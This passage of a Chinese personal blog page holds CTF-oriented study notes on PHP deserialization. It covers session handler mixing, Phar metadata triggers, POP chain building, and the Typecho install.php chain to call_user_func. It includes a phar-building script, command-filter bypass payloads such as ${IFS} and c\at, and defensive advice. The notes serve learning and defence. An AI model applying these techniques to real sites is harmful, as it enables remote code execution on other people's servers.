+<tr>
+<td><strong>处理器混用</strong></td>
+<td>写入和读取使用不同 session 处理器（最常见：写入 <code>php_serialize</code>，读取 <code>php</code>）</td>
+</tr>
+<tr>
+<td><strong>可控写入</strong></td>
+<td>能够向 <code>$_SESSION</code> 写入包含 <code>\|</code> 的数据（注册、留言、上传进度等）</td>
+</tr>
+<tr>
+<td><strong>可利用的类</strong></td>
+<td>代码中存在带危险魔术方法的类（<code>__destruct</code>, <code>__wakeup</code> 等）</td>
+</tr>
+<tr>
+<td><strong>无需 upload_progress 时</strong></td>
+<td>需要程序本身有 session 写入点，且用户可控制写入内容</td>
+</tr>
+<tr>
+<td><strong>需要 upload_progress 时</strong></td>
+<td>无需程序写入点，但需要 <code>session.upload_progress.enabled = On</code>（默认开启），且需要条件竞争绕过 <code>cleanup</code></td>
+</tr>
+</tbody>
+</table>
+<h4>4.4.7 CTF 中的 session 反序列化</h4>
+<p><strong>典型题目特征</strong>：</p>
+<ol>
+<li>代码中存在 <code>ini_set('session.serialize_handler', 'php')</code> 或 php.ini 中配置了不同处理器</li>
+<li>有可利用的魔术方法类但没有显式的 <code>unserialize()</code> 调用</li>
+<li>配合 <code>session.upload_progress</code> 时，需要编写条件竞争脚本</li>
+<li>PHP 版本较低时（&lt; 7），可利用的类更多</li>
+</ol>
+<p><strong>防御建议</strong>：</p>
+<ul>
+<li>统一 session 序列化处理器，避免混用</li>
+<li>关闭 <code>session.upload_progress.enabled</code>（如业务不需要）：<code>session.upload_progress.enabled = Off</code></li>
+<li>设置 <code>session.upload_progress.cleanup = On</code>（保持开启，迫使攻击者需要条件竞争）</li>
+<li>使用 <code>session.serialize_handler = php_serialize</code> 统一为安全格式</li>
+<li>对写入 <code>$_SESSION</code> 的数据做过滤，禁止包含 <code>|</code> 等特殊字符</li>
+</ul>
+<h3>4.5 Phar 反序列化</h3>
+<p><strong>核心概念</strong>：<code>phar://</code> 伪协议在解析 phar 文件时，会自动对 phar 文件内的 <strong>metadata</strong> 部分进行反序列化，绕过没有显式 <code>unserialize()</code> 调用的情况。</p>
+<pre><code class="language-php">// 即使代码中没有 unserialize() 直接调用
+// 但只要使用了 phar:// 协议，如：
+// include('phar://test.phar');  copy('phar://...');  file_get_contents('phar://...');
+// file_exists('phar://...');  is_dir('phar://...');  fopen('phar://...');
+// → 都会触发反序列化！
+</code></pre>
+<p><strong>构造 phar 文件</strong>：</p>
+<pre><code class="language-php">&lt;?php
+class TestObject {
+    public $cmd = 'whoami';
+}
+
+$phar = new Phar(&quot;test.phar&quot;);
+$phar-&gt;startBuffering();
+$phar-&gt;addFromString(&quot;test.txt&quot;, &quot;text&quot;);
+$phar-&gt;setStub(&quot;&lt;?php __HALT_COMPILER(); ?&gt;&quot;);
+
+$obj = new TestObject();
+$phar-&gt;setMetadata($obj);   // metadata 部分的类会被反序列化！
+$phar-&gt;stopBuffering();
+?&gt;
+</code></pre>
+<p><strong>触发方法</strong>（任意文件系统函数配合 <code>phar://</code> 协议即可）：</p>
+<pre><code class="language-php">file_exists(&quot;phar://./test.phar/test.txt&quot;);
+file_get_contents(&quot;phar://./test.phar/test.txt&quot;);
+is_dir(&quot;phar://./test.phar/test.txt&quot;);
+// 还有很多...
+</code></pre>
+<hr />
+<h2>五、POP 链构造</h2>
+<h3>5.1 什么是 POP 链</h3>
+<p><strong>POP (Property-Oriented Programming)</strong>：通过控制对象的属性，串联程序中已有的魔术方法，形成一条从"入口 → 中间跳板 → 危险函数(RCE/文件操作)"的调用链。</p>
+<h3>5.2 构造思路</h3>
+<pre><code>1. 找到反序列化入口点 ( unserialize($_GET['data']) )
+2. 寻找全局存在的类，列出其中的魔术方法
+3. 从危险函数反向寻找调用路径：
+   - 能执行命令的函数: eval(), system(), exec(), call_user_func(), 
+                        call_user_func_array(), assert(), preg_replace()/e, 
+                        create_function(), array_map()...
+   - 能操作文件的函数: file_put_contents(), file_get_contents(), unlink()...
+4. 串联魔术方法构造链
+</code></pre>
+<h3>5.3 典型的魔术方法跳板</h3>
+<pre><code>__destruct()  →  __toString()  →  __get()  →  __call()  →  __invoke()
+     ↑                ↑              ↑           ↑            ↑
+ 入口点①          入口点②        入口点③    入口点④      入口点⑤
+</code></pre>
+<h3>5.4 Typecho 反序列化漏洞 POP 链分析</h3>
+<p><strong>入口</strong> — <code>install.php</code>:</p>
+<pre><code class="language-php">$config = unserialize(base64_decode(Typecho_Cookie::get('__typecho_config')));
+</code></pre>
+<p>条件：<code>$_GET['finish']</code> 不为空 且 Referer 为站内地址。</p>
+<p><strong>完整调用链</strong>：</p>
+<pre><code>install.php (unserialize 入口)
+  → /var/Typecho/Db.php  __construct()
+    → 使用 . 拼接 $adapterName → 触发 __toString()
+  → /var/Typecho/Feed.php  __toString()
+    → 访问 $item['author']-&gt;screenName，属性不存在
+    → 触发 __get()
+  → /var/Typecho/Request.php  __get()
+    → 调用 $this-&gt;get($key)
+    → 进入 _applyFilter()
+    → call_user_func()  → 任意代码执行！
+</code></pre>
+<h3>5.5 命令执行常见过滤绕过</h3>
+<table>
+<thead>
+<tr>
+<th>过滤内容</th>
+<th>绕过方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>空格</td>
+<td><code>${IFS}</code>, <code>$IFS$9</code>, <code>&lt;&gt;</code>, <code>{cmd,args}</code>, <code>&lt;</code></td>
+</tr>
+<tr>
+<td>斜杠 <code>/</code></td>
+<td><code>${HOME:0:1}</code>, <code>${PATH:0:1}</code>, 管道符</td>
+</tr>
+<tr>
+<td>关键字(flag/cat)</td>
+<td>双写 <code>flflagag</code>, <code>c\at</code>, 变量拼接 <code>a=g;cat /fl$a</code>, base64 编码执行</td>
+</tr>
+<tr>
+<td>数字</td>
+<td><code>$((1+1))</code>, <code>$(($a+1))</code></td>
+</tr>
+<tr>
+<td>引号</td>
+<td>用 <code>&lt;</code> 重定向替代</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>六、漏洞形成条件与防御</h2>
+<h3>6.1 两个必要条件</h3>
+<ol>
+<li>程序中存在 <code>unserialize()</code> 且参数<strong>用户可控</strong></li>
+<li>程序中存在<strong>可利用的魔术方法</strong>（即使没有显式 <code>unserialize()</code>，Phar 反序列化也能触发）</li>
+</ol>
+<h3>6.2 防御建议</h3>
+<ul>
+<li><strong>不要反序列化用户输入</strong> — 这是根本解决方案</li>
+<li>对反序列化数据做严格的<strong>类型校验</strong>和<strong>白名单</strong>验证</li>
+<li>使用 <code>json_encode</code> / <code>json_decode</code> 替代 <code>serialize</code> / <code>unserialize</code></li>
+<li>仅允许反序列化受信任的类，可使用 <code>unserialize()</code> 的 <code>allowed_classes</code> 参数 (PHP 7+)</li>
+<li>删除不必要的 <code>install.php</code> 等一次性文件</li>
+<li>关闭 <code>session.upload_progress.enabled</code>（如业务不需要）</li>
+<li>使用 <code>hash_hmac</code> 对序列化数据签名，验证完整性</li>
+<li>及时更新 PHP 版本，修复已知的 <code>__wakeup()</code> 绕过等 CVE</li>
+</ul>
+<hr />
+<h2>七、CTF 常见考点</h2>
+<ol>
+<li><strong><code>__wakeup()</code> 绕过</strong> — 属性数量比实际多</li>
+<li><strong>protected/private 属性</strong> — null 字节 <code>%00</code> 构造</li>
+<li><strong>字符逃逸</strong> — 利用过滤规则进行序列化字符串注入</li>
+<li><strong>POP 链构造</strong> — 寻找类中可串联的魔术方法链</li>
+<li><strong>Phar 反序列化</strong> — 即使没有 <code>unserialize()</code> 也能触发</li>
+<li><strong>Session 反序列化</strong> — 处理器混用 + <code>upload_progress</code> 写 session</li>
+<li><strong>字符串逃逸 + 注入</strong> — 利用替换规则"吃掉"或"补充"序列化数据</li>
+<li><strong>绕过正则/GPC</strong> — base64、url 编码、大小写、hex 等绕过 WAF</li>
+</ol>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
